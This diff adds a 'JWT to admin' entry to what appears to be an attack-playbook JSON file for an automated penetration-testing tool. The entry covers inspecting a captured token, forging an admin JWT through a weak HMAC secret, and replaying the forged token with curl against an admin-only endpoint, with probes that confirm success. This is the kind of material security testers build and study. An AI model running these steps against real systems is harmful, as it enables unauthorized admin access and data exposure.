@@ -1370,6 +1370,62 @@
         "the callback comes from the app host, not ours"
       ],
       "record": "webshell_add"
+    },
+    {
+      "id": "jwt-to-admin",
+      "name": "JWT to admin",
+      "when": [
+        "jwt",
+        "bearer",
+        "token"
+      ],
+      "entry": "A captured JWT whose HMAC secret or claims may be weak enough to forge.",
+      "steps": [
+        {
+          "do": "Inspect the token and its claims",
+          "request": "jwt_inspect(token=...); record the algorithm, exp and any weak-secret hit",
+          "expect": "a concrete lead (weak secret, alg=none, or an admin-like claim)"
+        },
+        {
+          "do": "Forge an admin token with the weak secret",
+          "request": "jwt_forge(token=..., attack=weak_secret, claims={role:admin})",
+          "expect": "a token and an Authorization header",
+          "probe": {
+            "protocol": "tool",
+            "tool": "jwt_forge",
+            "tool_input": {
+              "token": "{{TOKEN}}",
+              "attack": "weak_secret",
+              "claims": {
+                "role": "admin"
+              }
+            },
+            "expect_contains": [
+              "\"ok\":true"
+            ]
+          }
+        },
+        {
+          "do": "Replay the forged token against an admin-only endpoint",
+          "request": "curl -H 'Authorization: Bearer {{FORGED_TOKEN}}' {{TARGET}}{{ADMIN_PATH}}",
+          "expect": "2xx and data only an administrator should see",
+          "probe": {
+            "method": "GET",
+            "path": "{{ADMIN_PATH}}",
+            "headers": {
+              "Authorization": "Bearer {{FORGED_TOKEN}}"
+            },
+            "expect_status": [
+              200
+            ]
+          }
+        }
+      ],
+      "verify": [
+        "the forged token is accepted by the target",
+        "the response contains data the original user could not read"
+      ],
+      "record": "report_finding"
     }
   ]
 }
